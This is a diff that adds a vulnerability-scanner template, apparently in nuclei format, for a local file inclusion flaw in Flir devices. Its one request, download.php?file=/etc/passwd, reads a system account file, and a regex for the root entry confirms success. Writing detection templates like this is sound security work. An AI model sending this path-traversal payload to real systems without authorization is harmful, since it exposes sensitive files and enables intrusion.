@@ -1,0 +1,31 @@
+id: flir-path-traversal
+name: Flir - Local File Inclusion
+author: pikpikcu
+severity: high
+description: Flir is vulnerable to local file inclusion.
+tags:
+- flir
+- lfi
+- vuln
+- nuclei
+references:
+- https://juejin.cn/post/6961370156484263972
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /download.php?file=/etc/passwd
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    condition: and
+    regex:
+    - (?-ms:root:.*:0:0:)
+  - type: status
+    status:
+    - 200
